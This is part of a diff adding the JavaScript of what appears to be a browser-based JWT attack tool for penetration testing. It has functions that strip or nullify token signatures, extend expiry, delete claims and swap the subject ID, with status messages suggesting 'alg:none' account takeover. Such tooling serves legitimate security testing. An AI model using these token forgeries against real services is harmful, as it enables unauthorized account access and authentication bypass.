+  showStatus(`Header "${key}" injected. Forward this token in Burp — server-side key lookup may be vulnerable.`, 'warn');
+}
+
+function removeClaim(key) {
+  const p = getPayloadObj();
+  if (!p) return;
+  delete p[key];
+  setPayload(p);
+  rebuildToken();
+  renderClaims(p);
+  showStatus(`Claim "${key}" removed from payload.`, 'ok');
+}
+
+function extendExp(years) {
+  const p = getPayloadObj();
+  if (!p) return;
+  const now = Math.floor(Date.now()/1000);
+  p.exp = now + (years * 365 * 24 * 3600);
+  setPayload(p);
+  rebuildToken();
+  renderClaims(p);
+  showStatus(`exp extended by ${years} year(s) → ${new Date(p.exp*1000).toLocaleString()}. Test if server enforces expiry server-side.`, 'ok');
+}
+
+function applyEmptySig() {
+  originalParts.s = '';
+  rebuildToken();
+  showStatus('Signature stripped. Token ends with a dot (header.payload.). Test against JWT libs that skip validation on empty sig.', 'warn');
+}
+
+function applyNullSig() {
+  originalParts.s = 'null';
+  rebuildToken();
+  showStatus('Signature set to literal "null". Some JS-based JWT libs may parse this as null and skip verification.', 'warn');
+}
+
+function injectSubPrompt() {
+  const newId = prompt('Enter target user ID (sub/user_id):', '1');
+  if (newId === null) return;
+  const p = getPayloadObj();
+  if (!p) return;
+  if ('user_id' in p) p.user_id = newId;
+  else if ('userId' in p) p.userId = newId;
+  else p.sub = newId;
+  setPayload(p);
+  rebuildToken();
+  renderClaims(p);
+  showStatus(`Subject ID set to "${newId}". Combine with alg:none for potential account takeover.`, 'warn');
+}
+
+// ── HELPERS ──────────────────────────────────────────────────────────────
+function getHeaderObj() {
+  try { return JSON.parse(document.getElementById('header-json').value); }
+  catch(e) { showStatus('Header JSON invalid: ' + e.message, 'err'); return null; }
+}
+function getPayloadObj() {
+  try { return JSON.parse(document.getElementById('payload-json').value); }
+  catch(e) { showStatus('Payload JSON invalid: ' + e.message, 'err'); return null; }
+}
+function setHeader(h) { document.getElementById('header-json').value = JSON.stringify(h, null, 2); }
+function setPayload(p) { document.getElementById('payload-json').value = JSON.stringify(p, null, 2); }
+
+function copyToken() {
+  const el = document.getElementById('output-token');
+  const txt = el.dataset.raw || el.innerText;
+  navigator.clipboard.writeText(txt).then(()=>showStatus('Token copied to clipboard!', 'ok'));
+}
+function copyHeader() {
+  const txt = document.getElementById('header-json').value;
+  navigator.clipboard.writeText(txt).then(()=>showStatus('Header JSON copied!', 'ok'));
+}
+function copyPayload() {
+  const txt = document.getElementById('payload-json').value;
+  navigator.clipboard.writeText(txt).then(()=>showStatus('Payload JSON copied!', 'ok'));
+}
+function exportAll() {
+  try {
+    const out = {
+      original_token: document.getElementById('jwt-raw').value.trim(),
+      header: JSON.parse(document.getElementById('header-json').value),
+      payload: JSON.parse(document.getElementById('payload-json').value),
+      modified_token: document.getElementById('output-token').dataset.raw || '',
+      exported_at: new Date().toISOString()
+    };
+    const blob = new Blob([JSON.stringify(out, null, 2)], {type:'application/json'});
+    const a = document.createElement('a'); a.href = URL.createObjectURL(blob);
+    a.download = 'jwt-edit-' + Date.now() + '.json'; a.click();
+  } catch(e) { showStatus('Export failed: ' + e.message, 'err'); }
+}
+
+function toggleAttack(head) {
+  const body = head.nextElementSibling;
+  const arr = head.querySelector('.arr');
+  const isOpen = body.classList.contains('open');
+  document.querySelectorAll('.attack-body.open').forEach(b => {
+    b.classList.remove('open');
+    b.previousElementSibling.querySelector('.arr').textContent = '▼';
+  });
+  if (!isOpen) { body.classList.add('open'); arr.textContent = '▲'; }
+}
+
+function showStatus(msg, type) {
+  const el = document.getElementById('status-msg');
+  el.textContent = msg;
+  el.className = 'status-msg ' + type;
+}
+
+function clearAll() {
+  document.getElementById('jwt-raw').value = '';
+  document.getElementById('header-json').value = '';
+  document.getElementById('payload-json').value = '';
+  document.getElementById('sig-display').textContent = '—';
+  document.getElementById('jwt-colored').innerHTML = '<span style="color:var(--muted);font-size:11px">Paste a JWT above to see it colored...</span>';
+  document.getElementById('output-token').innerHTML = '<span style="color:var(--muted)">Modify a part above or apply an attack preset...</span>';
+  document.getElementById('output-token').dataset.raw = '';
+  document.getElementById('claims-wrap').style.display = 'none';
+  document.getElementById('diff-wrap').style.display = 'none';
+  document.getElementById('diff-empty').style.display = 'block';
+  originalParts = { h:'', p:'', s:'' };
+  originalPayload = {};
+  document.getElementById('status-msg').className = 'status-msg';
+}
+
+function clearDisplay() {
+  document.getElementById('jwt-colored').innerHTML = '<span style="color:var(--muted);font-size:11px">Paste a JWT above to see it colored...</span>';
+}
+
+function escHtml(str) {
+  return String(str).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;');
+}
+
+// Auto-decode the placeholder on load to demo
+window.addEventListener('load', () => {
+  const demo = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwicm9sZSI6InVzZXIiLCJlbWFpbCI6InVzZXJAZXhhbXBsZS5jb20iLCJpYXQiOjE1MTYyMzkwMjIsImV4cCI6OTk5OTk5OTk5OX0.fake_sig';
+  document.getElementById('jwt-raw').value = demo;
+  decodeJWT();
+});
+</script>
+</body>
+</html>
